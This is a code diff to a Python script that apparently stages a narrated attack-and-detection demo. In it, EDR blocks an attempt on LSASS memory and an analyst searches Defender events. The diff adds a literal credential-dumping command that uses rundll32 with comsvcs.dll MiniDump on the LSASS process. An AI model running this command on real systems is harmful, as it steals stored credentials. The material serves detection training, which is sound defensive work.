@@ -167,11 +167,15 @@ def s02_entry():
 
 
 def s03_memory():
-    b = red("The fast way", "Every password in use sits in one process: LSASS. He reaches for its memory.")
-    b += rdp(["cls"], hold=1) + atomic("T1003.001-2", hold=16)
-    b += red("The door is guarded", "The EDR cut him off. A careful man does not push a guarded door twice.", status="BLOCKED")
-    b += wait(7)
-    b += expect("index=defender host=FS01 (EventCode=1116 OR EventCode=1117 OR \"<EventID>1116</EventID>\" OR \"<EventID>1117</EventID>\") _time>={t0}", 150)
+    b = red("The fast way", "Every password in use sits in one process: LSASS. He reaches straight for its memory.")
+    b += rdp(["cls", "$p=(Get-Process lsass).Id",
+              "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=6)
+    b += red("The door is guarded", "The EDR cut him off at the word. A careful man does not push a guarded door twice.", status="BLOCKED")
+    b += rdp(["cls", "Get-MpThreatDetection | Sort-Object InitialDetectionTime | "
+              "Select-Object -Last 1 ThreatID, @{n='Action';e={$_.RemediationAction}}, InitialDetectionTime | Format-List"], hold=7)
+    b += hidden([{"do": "run", "session": "analyst", "win": ANALYST,
+                  "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1003.001-2.at"}])
+    b += expect("index=defender host=FS01 (EventCode=1116 OR EventCode=1117 OR \"<EventID>1116</EventID>\" OR \"<EventID>1117</EventID>\") _time>={t0}", 210)
     return b
 
 
